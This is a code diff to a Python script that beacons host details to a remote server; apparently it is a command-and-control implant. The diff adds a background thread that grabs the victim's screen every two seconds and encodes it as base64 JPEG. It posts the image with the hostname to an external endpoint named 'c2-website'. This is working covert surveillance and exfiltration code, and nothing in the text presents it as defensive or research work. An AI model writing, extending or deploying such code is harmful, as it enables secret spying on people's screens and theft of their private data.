@@ -5,6 +5,10 @@ import psutil
 import time
 import platform
 import os
+import base64
+import io
+from PIL import ImageGrab
+import threading
 
 def get_public_ip():
     try:
@@ -53,6 +57,31 @@ def get_system_info():
         'processor': platform.processor()
     }
 
+def capture_screen():
+    try:
+        screenshot = ImageGrab.grab()
+        screenshot = screenshot.resize((800, 600))
+        buffer = io.BytesIO()
+        screenshot.save(buffer, format='JPEG', quality=50)
+        img_str = base64.b64encode(buffer.getvalue()).decode()
+        return img_str
+    except Exception as e:
+        print(f"Screenshot error: {e}")
+        return None
+
+def send_screenshot():
+    while True:
+        try:
+            screen_data = capture_screen()
+            if screen_data:
+                name = socket.gethostname()
+                url = 'https://c2-website.vercel.app/screenshot'
+                data = {'name': name, 'screenshot': screen_data}
+                requests.post(url, json=data, timeout=5)
+        except Exception as e:
+            print(f"Screenshot send error: {e}")
+        time.sleep(2)
+
 def connect():
     name = socket.gethostname()
     public_ip = get_public_ip()
@@ -84,6 +113,8 @@ def connect():
 
 if __name__ == '__main__':
     connect()
+    screenshot_thread = threading.Thread(target=send_screenshot, daemon=True)
+    screenshot_thread.start()
     while True:
         time.sleep(10)
         connect()
